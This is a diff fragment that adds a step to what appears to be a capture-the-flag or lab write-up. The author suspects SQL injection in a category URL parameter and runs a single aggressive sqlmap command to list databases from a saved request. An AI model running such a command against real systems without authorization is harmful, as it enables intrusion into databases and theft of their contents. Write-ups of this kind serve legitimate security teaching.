@@ -115,5 +115,13 @@ The categories are being passed into a URL parameter
 
 It may be vulnerable to SQLi
 
+Ill grab the request from my proxy and place it in a file
 
+# SQL injection
+
+```python
+❯❯❯ sqlmap -r request.txt --level=4 --risk=3 --flush-session --dbs --batch
+
+
+```
 
